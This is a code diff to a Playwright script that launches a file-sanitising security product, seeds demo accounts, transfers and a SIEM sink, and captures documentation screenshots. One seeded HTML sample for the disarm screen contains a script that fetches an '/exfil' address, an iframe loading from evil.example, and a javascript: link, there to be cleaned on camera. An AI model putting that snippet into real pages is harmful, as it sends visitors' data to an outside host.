@@ -7,6 +7,7 @@
  * and captures high-DPI screenshots into docs/assets/screenshots/.
  */
 import fs from 'node:fs';
+import net from 'node:net';
 import os from 'node:os';
 import path from 'node:path';
 import { spawn } from 'node:child_process';
@@ -15,7 +16,7 @@ import { chromium } from '@playwright/test';
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const REPO_ROOT = path.resolve(__dirname, '..', '..');
-const OUT_DIR = path.join(REPO_ROOT, 'docs', 'assets', 'screenshots');
+const OUT_DIR = process.env.GANTRY_SHOT_DIR || path.join(REPO_ROOT, 'docs', 'assets', 'screenshots');
 
 const PORT = Number(process.env.GANTRY_SHOT_PORT || 18197);
 const ICAP_PORT = Number(process.env.GANTRY_SHOT_ICAP_PORT || 11347);
@@ -149,6 +150,18 @@ async function apiLogin(user, password) {
   return setCookie.split(';')[0];
 }
 
+/** Send something to the API, and stop if it is refused: a picture without its data says nothing. */
+async function post(cookie, address, body) {
+  const isForm = body instanceof FormData;
+  const res = await fetch(`${BASE_URL}${address}`, {
+    method: 'POST',
+    headers: { Cookie: cookie, Origin: BASE_URL, ...(isForm ? {} : { 'Content-Type': 'application/json' }) },
+    body: isForm ? body : JSON.stringify(body),
+  });
+  if (!res.ok) throw new Error(`${address}: ${res.status} ${await res.text()}`);
+  return (await res.json()).api_response;
+}
+
 async function submitFile(cookie, filename, buffer, metadata) {
   const fd = new FormData();
   fd.append('bin', new Blob([buffer]), filename);
@@ -181,6 +194,10 @@ async function main() {
   const bin = resolveGantryBinary();
   console.log(`Starting Gantry (${bin}) on ${BASE_URL} (ICAP :${ICAP_PORT})...`);
 
+  // A log server that takes everything, so that the page shows a destination that works.
+  const logs = net.createServer((socket) => socket.on('error', () => undefined).resume());
+  await new Promise((done) => logs.listen(0, '127.0.0.1', done));
+
   const srv = spawn(
     bin,
     [
@@ -192,6 +209,8 @@ async function main() {
       ADMIN_PASS,
       '--icap-bind',
       `127.0.0.1:${ICAP_PORT}`,
+      '--icap-upload-policy',
+      'external-exchange',
     ],
     { stdio: 'ignore' }
   );
@@ -207,42 +226,25 @@ async function main() {
     const adminCookie = await apiLogin('admin', ADMIN_PASS);
 
     // Seed secondary analyst account for realistic two-person SoD quarantine items
-    await fetch(`${BASE_URL}/api/v4/user/analyst`, {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-        Cookie: adminCookie,
-        Origin: BASE_URL,
-      },
-      body: JSON.stringify({
-        uname: 'analyst',
+    await post(adminCookie, '/api/v4/user/analyst', {
         name: 'Maya Chen',
         email: 'maya.chen@agency.example',
         password: 'analyst-demo-password-2026',
         classification: 'TLP:AMBER',
         is_admin: false,
-        roles: ['submitter', 'analyst'],
-      }),
-    });
+        roles: ['submission_create', 'submission_view'],
+      });
     const analystCookie = await apiLogin('analyst', 'analyst-demo-password-2026');
 
     // Seed SIEM sink for Status screenshot
-    await fetch(`${BASE_URL}/api/v4/system/sinks/`, {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-        Cookie: adminCookie,
-        Origin: BASE_URL,
-      },
-      body: JSON.stringify({
+    await post(adminCookie, '/api/v4/system/sinks/', {
         name: 'SOC Sentinel CEF Forwarder',
         kind: 'cef_syslog',
-        host: '198.51.100.10',
-        port: 514,
+        host: '127.0.0.1',
+        port: logs.address().port,
         protocol: 'tcp',
         min_score: 100,
-      }),
-    });
+      });
 
     // Seed realistic submissions
     const psInner =
@@ -340,22 +342,11 @@ async function main() {
       fd.append('target_classification', item.target_classification);
       fd.append('retention_purpose', 'Cross-domain governance review');
       fd.append('urgent', String(item.urgent));
-      await fetch(`${BASE_URL}/api/v4/transfer/submit`, {
-        method: 'POST',
-        headers: { Cookie: analystCookie, Origin: BASE_URL },
-        body: fd,
-      });
+      await post(analystCookie, '/api/v4/transfer/submit', fd);
     }
 
     // Seed an external dropbox share
-    await fetch(`${BASE_URL}/api/v4/shares`, {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-        Cookie: adminCookie,
-        Origin: BASE_URL,
-      },
-      body: JSON.stringify({
+    await post(adminCookie, '/api/v4/shares', {
         entity_name: 'APRA Regulated Entity — BankCo Pty Ltd',
         folder_label: '2026-Q4-prudential-returns',
         mode: 'write_only',
@@ -366,8 +357,7 @@ async function main() {
         classification: 'TLP:AMBER',
         retention_days: 90,
         retention_purpose: 'Statutory quarterly reporting intake',
-      }),
-    });
+      });
 
     const browser = await chromium.launch({ executablePath: resolveChrome() });
     const context = await browser.newContext({
@@ -409,9 +399,10 @@ async function main() {
         '<!doctype html><html><head><title>Q4 Statement</title></head><body onload="beacon()"><h1>Statement #4821</h1><script>fetch("http://198.51.100.42/exfil")</script><iframe src="https://evil.example/loader"></iframe><a href="javascript:void(0)">Download receipt</a><p>Balance due: $14,200.00</p></body></html>'
       ),
     });
-    await page.getByRole('button', { name: /Clean & rebuild/i }).click();
-    await page.waitForSelector('text=Sanitised', { timeout: 15_000 });
-    await page.waitForTimeout(400);
+    await page.getByRole('button', { name: 'Clean file', exact: true }).click();
+    await page.getByText('Cleaned', { exact: true }).first().waitFor({ timeout: 30_000 });
+    // Not with the message that covers the list.
+    await page.getByText(/^Rebuilt /).waitFor({ state: 'hidden', timeout: 20_000 });
     await page.screenshot({ path: path.join(OUT_DIR, '03-cdr-disarm.png') });
     console.log('Captured 03-cdr-disarm.png');
 
@@ -426,7 +417,7 @@ async function main() {
     await page.screenshot({ path: path.join(OUT_DIR, '04-alerts-triage.png') });
     console.log('Captured 04-alerts-triage.png');
 
-    // 05 - Analysis Services (all 14 pure-Rust services)
+    // 05 - Analysis Services 
     await page.goto(`${BASE_URL}/manage/services`, { waitUntil: 'networkidle' });
     await page.waitForTimeout(400);
     await page.screenshot({ path: path.join(OUT_DIR, '05-services.png') });
@@ -434,7 +425,9 @@ async function main() {
 
     // 06 - System Status (ICAP, OpenAPI 3.1, SIEM sinks)
     await page.goto(`${BASE_URL}/status`, { waitUntil: 'networkidle' });
-    await page.waitForTimeout(500);
+    await page.getByText('Connections', { exact: true }).click();
+    await page.getByText('SOC Sentinel CEF Forwarder').first().waitFor();
+    await page.waitForTimeout(300);
     await page.screenshot({ path: path.join(OUT_DIR, '06-siem-status.png') });
     console.log('Captured 06-siem-status.png');
 
@@ -446,7 +439,12 @@ async function main() {
 
     // 08 - Gatekeeper Workbench (with live evaluation)
     await page.goto(`${BASE_URL}/gatekeeper`, { waitUntil: 'networkidle' });
+    const check = page.getByRole('button', { name: 'Check file' });
+    await check.click();
+    await check.waitFor();
+    await page.waitForLoadState('networkidle');
     await page.waitForTimeout(400);
+    await check.evaluate((it) => it.closest('section, .g-surface')?.scrollIntoView({ block: 'start' }));
     await page.screenshot({ path: path.join(OUT_DIR, '08-gatekeeper.png') });
     console.log('Captured 08-gatekeeper.png');
 
@@ -454,16 +452,18 @@ async function main() {
     await page.goto(`${BASE_URL}/transfers`, { waitUntil: 'networkidle' });
     await page.waitForTimeout(500);
     const firstQItem = page.locator('text=briefing-extract-secret-to-protected.csv').first();
-    if (await firstQItem.isVisible()) {
-      await firstQItem.click();
-      await page.waitForTimeout(300);
-    }
+    await firstQItem.click();
+    // High enough for the buttons under the reasons.
+    await page.setViewportSize({ width: 1440, height: 980 });
+    await page.getByText('Mark remediated').waitFor();
+    await page.waitForTimeout(300);
     await page.screenshot({ path: path.join(OUT_DIR, '09-transfers.png') });
     console.log('Captured 09-transfers.png');
 
     await browser.close();
   } finally {
     srv.kill('SIGTERM');
+    logs.close();
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
 }
